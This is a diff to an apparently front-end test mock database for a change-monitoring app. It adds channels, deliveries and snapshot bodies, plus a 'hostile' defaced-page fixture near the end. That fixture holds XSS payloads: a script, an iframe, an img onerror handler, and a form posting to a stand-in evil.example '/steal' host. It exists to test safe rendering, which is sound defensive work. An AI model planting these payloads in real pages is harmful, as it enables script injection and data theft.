@@ -1,20 +1,30 @@
 import type {
   ApiToken,
+  Channel,
   ChangeDetail,
+  Delivery,
   Member,
   SessionInfo,
   SessionState,
   Snapshot,
   Watch,
 } from "../api/types";
-import { makeChange, makeSnapshot, makeWatch } from "./fixtures";
+import { makeChange, makeChannel, makeDelivery, makeSnapshot, makeWatch } from "./fixtures";
 
 /** In-memory backend state for MSW handlers. Reset after every test. */
 export interface Db {
   watches: Watch[];
   changes: ChangeDetail[];
   snapshots: Snapshot[];
+  /** Snapshot id to stored body text. */
+  bodies: Record<string, string>;
   checks: string[];
+  channels: Channel[];
+  /** Watch id to mapped channel ids. */
+  watchChannels: Record<string, string[]>;
+  deliveries: Delivery[];
+  /** Every channel secret the API was sent, to prove it is never echoed. */
+  secrets: string[];
   session: SessionState;
   tokens: ApiToken[];
   members: Member[];
@@ -51,49 +61,48 @@ export function signedOut(setupRequired = false): SessionState {
   };
 }
 
-export const db: Db = {
-  watches: [],
-  changes: [],
-  snapshots: [],
-  checks: [],
-  session: ownerSession(),
-  tokens: [],
-  members: [],
-  sessions: [],
-  csrfSeen: [],
-};
-
-export function resetDb() {
-  db.watches = [];
-  db.changes = [];
-  db.snapshots = [];
-  db.checks = [];
-  db.session = ownerSession();
-  db.tokens = [];
-  db.members = [
-    {
-      user_id: "u-owner",
-      email: "owner@example.com",
-      display_name: "Olive Owner",
-      role: "owner",
-      joined_at: "2026-12-01T10:00:00Z",
-    },
-  ];
-  db.sessions = [
-    {
-      id: "s-1",
-      ip: "203.0.113.5",
-      user_agent: "Firefox on Linux",
-      created_at: "2026-12-01T10:00:00Z",
-      last_seen_at: "2026-12-11T10:00:00Z",
-      expires_at: "2026-12-18T10:00:00Z",
-      current: true,
-    },
-  ];
-  db.csrfSeen = [];
+function empty(): Db {
+  return {
+    watches: [],
+    changes: [],
+    snapshots: [],
+    bodies: {},
+    checks: [],
+    channels: [],
+    watchChannels: {},
+    deliveries: [],
+    secrets: [],
+    session: ownerSession(),
+    tokens: [],
+    members: [
+      {
+        user_id: "u-owner",
+        email: "owner@example.com",
+        display_name: "Olive Owner",
+        role: "owner",
+        joined_at: "2026-12-01T10:00:00Z",
+      },
+    ],
+    sessions: [
+      {
+        id: "s-1",
+        ip: "203.0.113.5",
+        user_agent: "Firefox on Linux",
+        created_at: "2026-12-01T10:00:00Z",
+        last_seen_at: "2026-12-11T10:00:00Z",
+        expires_at: "2026-12-18T10:00:00Z",
+        current: true,
+      },
+    ],
+    csrfSeen: [],
+  };
 }
 
-resetDb();
+export const db: Db = empty();
+
+export function resetDb() {
+  Object.assign(db, empty());
+}
 
 /** A small realistic dataset used by most screen tests. */
 export function seedDefault() {
@@ -141,5 +150,45 @@ export function seedDefault() {
       error: "HTTP 503 Service Unavailable",
     }),
   ];
-  return { w1, w2, w3 };
+  const ch1 = makeChannel();
+  const ch2 = makeChannel({
+    id: "aaaaaaa2-aaaa-4aaa-8aaa-aaaaaaaaaaa2",
+    name: "Paused webhook",
+    config: { url: "https://hooks.example.net/lookout" },
+    enabled: false,
+    min_severity: "high",
+  });
+  db.channels = [ch1, ch2];
+  db.watchChannels = { [w1.id]: [ch1.id] };
+  db.deliveries = [
+    makeDelivery(),
+    makeDelivery({
+      id: "ddddddd2-dddd-4ddd-8ddd-ddddddddddd2",
+      channel_id: ch2.id,
+      channel_name: ch2.name,
+      status: "dead",
+      attempts: 6,
+      last_status_code: 500,
+      last_error: "receiver returned HTTP 500",
+      sent_at: null,
+    }),
+  ];
+  db.bodies = {
+    [SNAP_BEFORE]: "<h1>Welcome</h1>\n<p>Footer</p>\n",
+    [SNAP_AFTER]: HOSTILE_BODY,
+  };
+  return { w1, w2, w3, ch1, ch2 };
 }
+
+export const SNAP_BEFORE = "99999999-9999-4999-8999-999999999991";
+export const SNAP_AFTER = "99999999-9999-4999-8999-999999999992";
+
+/** A defaced snapshot with script, iframe and a form: must never run or submit. */
+export const HOSTILE_BODY = [
+  "<h1>Hacked by nobody</h1>",
+  "<script>window.__pwned = 1; parent.__pwned = 1;</script>",
+  '<iframe src="https://evil.example/frame"></iframe>',
+  '<form action="https://evil.example/steal"><input name="p"><button>Go</button></form>',
+  '<img src=x onerror="parent.__pwned=1">',
+  "",
+].join("\n");
